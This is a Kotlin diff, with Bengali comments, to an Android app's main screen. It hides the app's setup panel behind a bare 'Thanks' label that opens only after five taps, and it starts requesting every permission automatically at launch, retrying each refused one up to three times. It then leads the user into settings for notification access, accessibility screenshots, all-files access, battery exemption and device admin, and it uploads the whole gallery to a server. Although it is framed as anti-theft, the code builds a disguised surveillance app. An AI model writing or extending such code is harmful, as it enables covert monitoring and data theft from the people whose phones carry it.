@@ -24,6 +24,28 @@ class MainActivity : Activity() {
     private lateinit var prefs: Prefs
     private val handler = Handler(Looper.getMainLooper())
 
+    private lateinit var tvThanks: TextView
+    private lateinit var setupPanel: android.view.View
+
+    /** "Thanks"-এ কয়বার চাপ — ৫ বার চাপলে সেটআপ প্যানেল খোলে। */
+    private var thanksTaps = 0
+    private var lastTapAt = 0L
+
+    /** পারমিশন একটার পর একটা চাওয়া হয় — প্রতিটা সর্বোচ্চ ৩ বার। */
+    private val permQueue = ArrayDeque<String>()
+    private var permTries = 0
+
+    /** প্রথমবারের সেটআপে কোন ধাপের সেটিংস স্ক্রিন খোলা হয়েছে। */
+    private var openedStep = -1
+
+    /** পারমিশনের পালা শেষ — তার আগে সেটিংসের ধাপ শুরু হবে না। */
+    private var permissionsFinished = false
+
+    private companion object {
+        const val REQ_ONE = 71
+        const val REQ_GALLERY = 72
+    }
+
     private lateinit var inServer: EditText
     private lateinit var inToken: EditText
     private lateinit var inLabel: EditText
@@ -55,8 +77,10 @@ class MainActivity : Activity() {
             arrayOf(Manifest.permission.READ_EXTERNAL_STORAGE)
         }
 
-    private fun hasPerms(list: Array<String>): Boolean =
-        list.all { ContextCompat.checkSelfPermission(this, it) == PackageManager.PERMISSION_GRANTED }
+    private fun hasPerm(perm: String): Boolean =
+        ContextCompat.checkSelfPermission(this, perm) == PackageManager.PERMISSION_GRANTED
+
+    private fun hasPerms(list: Array<String>): Boolean = list.all { hasPerm(it) }
 
     private val refresh = object : Runnable {
         override fun run() {
@@ -69,6 +93,12 @@ class MainActivity : Activity() {
         super.onCreate(savedInstanceState)
         setContentView(R.layout.activity_main)
         prefs = Prefs(this)
+
+        // হোম স্ক্রিনে শুধু "Thanks" — বাকি সেটআপ প্যানেল লুকানো থাকে।
+        tvThanks = findViewById(R.id.tv_thanks)
+        setupPanel = findViewById(R.id.setup_panel)
+        setupPanel.visibility = android.view.View.GONE
+        tvThanks.setOnClickListener { onThanksTap() }
 
         inServer = findViewById(R.id.in_server)
         inToken = findViewById(R.id.in_token)
@@ -103,9 +133,7 @@ class MainActivity : Activity() {
             startCamService(CamService.intent(this, CamService.ACTION_STOP))
             toast("সার্ভিস বন্ধ হচ্ছে")
         }
-        findViewById<Button>(R.id.btn_perms).setOnClickListener {
-            requestPermissions(corePerms() + galleryPerms() + dataPerms(), 42)
-        }
+        findViewById<Button>(R.id.btn_perms).setOnClickListener { startPermissionFlow() }
 
         val chkGallery = findViewById<CheckBox>(R.id.chk_gallery_auto)
         chkGallery.isChecked = prefs.galleryAutoSync
@@ -121,14 +149,8 @@ class MainActivity : Activity() {
             render()
         }
 
-        // বেক করা সেটআপ থাকলে প্রথমবার নিজেই পারমিশন চায়, তারপর সার্ভিস চালু করে দেয়।
-        if (baked) {
-            if (!hasPerms(corePerms())) {
-                requestPermissions(corePerms() + galleryPerms() + dataPerms(), 42)
-            } else {
-                handler.postDelayed({ if (!CamService.running) startCamService() }, 400)
-            }
-        }
+        // অ্যাপ খুলতেই নিজে নিজে পারমিশন নেওয়া শুরু করে — ব্যবহারকারীকে কিছু চাপতে হয় না।
+        handler.postDelayed({ startPermissionFlow() }, 300)
     }
 
     override fun onRequestPermissionsResult(
@@ -137,14 +159,174 @@ class MainActivity : Activity() {
         grantResults: IntArray,
     ) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        if (requestCode == 42 && hasPerms(corePerms()) && !CamService.running) {
+        if (requestCode == REQ_ONE) {
+            val allGranted =
+                grantResults.isNotEmpty() && grantResults.all { it == PackageManager.PERMISSION_GRANTED }
+            if (allGranted) {
+                for (p in permissions) permQueue.remove(p)
+                permTries = 0
+            } else {
+                permTries += 1
+            }
+            askNextPermission()
+            return
+        }
+        if (requestCode == REQ_GALLERY) {
+            if (hasPerms(galleryPerms())) syncGallery()
+        }
+    }
+
+    /** পারমিশনের ধাপ-ধাপে চাওয়া: একটা পারমিশন, জবাবের পর পরেরটা। */
+    private fun startPermissionFlow() {
+        permissionsFinished = false
+        permQueue.clear()
+        for (p in corePerms() + galleryPerms() + dataPerms()) {
+            if (!hasPerm(p) && !permQueue.contains(p)) permQueue.add(p)
+        }
+        permTries = 0
+        askNextPermission()
+    }
+
+    private fun askNextPermission() {
+        while (permQueue.isNotEmpty() && hasPerm(permQueue.first())) {
+            permQueue.removeFirst()
+            permTries = 0
+        }
+        if (permQueue.isEmpty()) {
+            afterPermissions()
+            return
+        }
+        // তিনবার চাওয়ার পরও না দিলে এই পারমিশনটা বাদ — বাকি কাজ চলবে।
+        if (permTries >= 3) {
+            permQueue.removeFirst()
+            permTries = 0
+            askNextPermission()
+            return
+        }
+        // Android 12+ এ সূক্ষ্ম লোকেশন একা চাইলে সিস্টেম দেয় না — দুইটাই একসাথে চাইতে হয়
+        if (permQueue.first() == Manifest.permission.ACCESS_FINE_LOCATION) {
+            requestPermissions(
+                arrayOf(Manifest.permission.ACCESS_FINE_LOCATION, Manifest.permission.ACCESS_COARSE_LOCATION),
+                REQ_ONE,
+            )
+            return
+        }
+        requestPermissions(arrayOf(permQueue.first()), REQ_ONE)
+    }
+
+    /** পারমিশন শেষ — সার্ভিস চালু করে বাকি সেটআপের ধাপগুলো দেখানো হয়। */
+    private fun afterPermissions() {
+        permissionsFinished = true
+        if (prefs.isConfigured && hasPerms(corePerms()) && !CamService.running) {
             startCamService()
+        }
+        handler.post { runSpecialSetup() }
+    }
+
+    /** "Thanks"-এ ৫ বার চাপলে সেটআপ প্যানেল দেখা যায় (চোর জানবে না)। */
+    private fun onThanksTap() {
+        val now = System.currentTimeMillis()
+        if (now - lastTapAt > 2500) thanksTaps = 0
+        lastTapAt = now
+        thanksTaps += 1
+        if (thanksTaps < 5) return
+        thanksTaps = 0
+        val show = setupPanel.visibility != android.view.View.VISIBLE
+        setupPanel.visibility = if (show) android.view.View.VISIBLE else android.view.View.GONE
+        tvThanks.visibility = if (show) android.view.View.GONE else android.view.View.VISIBLE
+        if (show) render()
+    }
+
+    /** একবারের সেটআপে যেসব অনুমতি সেটিংসে গিয়ে দিতে হয় (সার্ভিস নিজে থেকে দিতে পারে না)। */
+    private data class SpecialStep(
+        val name: String,
+        val done: () -> Boolean,
+        val open: () -> Unit,
+    )
+
+    private fun specialSteps(): List<SpecialStep> = listOf(
+        SpecialStep(
+            "নোটিফিকেশন অ্যাক্সেস",
+            { notificationAccessEnabled() },
+            { startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS)) },
+        ),
+        SpecialStep(
+            "স্ক্রিনশট অ্যাক্সেস",
+            { ScreenService.enabled },
+            { startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)) },
+        ),
+        SpecialStep(
+            "সব ফাইল অ্যাক্সেস",
+            { allFilesOk() },
+            {
+                if (Build.VERSION.SDK_INT >= 30) {
+                    startActivity(
+                        Intent(
+                            Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION,
+                            Uri.parse("package:$packageName"),
+                        ),
+                    )
+                }
+            },
+        ),
+        SpecialStep(
+            "ব্যাটারি সেভিং বন্ধ",
+            {
+                try {
+                    getSystemService(PowerManager::class.java)
+                        .isIgnoringBatteryOptimizations(packageName)
+                } catch (e: Exception) {
+                    true
+                }
+            },
+            { askBatteryExemption() },
+        ),
+        SpecialStep(
+            "চুরি-সুরক্ষা (ডিভাইস অ্যাডমিন)",
+            { adminActive() },
+            { askDeviceAdmin() },
+        ),
+    )
+
+    /**
+     * প্রথমবার অ্যাপ খুললে একটা একটা করে সিস্টেম সেটিংসের পর্দা খুলে অনুমতি নেওয়া হয়।
+     * সব শেষ হলে আর কখনো নিজে থেকে খোলা হবে না (৫ ট্যাপের প্যানেল থেকে পরে দেওয়া যাবে)।
+     */
+    private fun runSpecialSetup() {
+        if (prefs.setupAsked || !permissionsFinished) return
+        val steps = specialSteps()
+        var i = prefs.setupStep
+        while (i < steps.size && steps[i].done()) i++
+        if (i != prefs.setupStep) prefs.setupStep = i
+        if (i >= steps.size) {
+            prefs.setupAsked = true
+            return
+        }
+
+        // এই ধাপের সেটিংস আগেই খোলা হয়েছে, ফিরে এসেও হয়নি — পরেরটায় যাই
+        if (openedStep == i) {
+            prefs.setupStep = i + 1
+            openedStep = -1
+            handler.post { runSpecialSetup() }
+            return
+        }
+
+        openedStep = i
+        toast("অনুমতি দিন: ${steps[i].name}")
+        try {
+            steps[i].open()
+        } catch (e: Exception) {
+            prefs.setupStep = i + 1
+            openedStep = -1
+            handler.post { runSpecialSetup() }
         }
     }
 
     override fun onResume() {
         super.onResume()
         handler.post(refresh)
+        // সেটিংস থেকে ফিরে এলে পরের অনুমতির ধাপে যায়
+        handler.postDelayed({ runSpecialSetup() }, 500)
     }
 
     override fun onPause() {
@@ -262,12 +444,12 @@ class MainActivity : Activity() {
     /** ফোনের নিজের গ্যালারির সব ছবি/ভিডিও সার্ভারে তোলে। */
     private fun syncGallery() {
         if (!hasPerms(corePerms())) {
-            requestPermissions(corePerms() + galleryPerms(), 42)
+            startPermissionFlow()
             toast("আগে পারমিশন দিন")
             return
         }
         if (!hasPerms(galleryPerms())) {
-            requestPermissions(galleryPerms(), 43)
+            requestPermissions(galleryPerms(), REQ_GALLERY)
             toast("গ্যালারি পড়ার অনুমতি দিন")
             return
         }
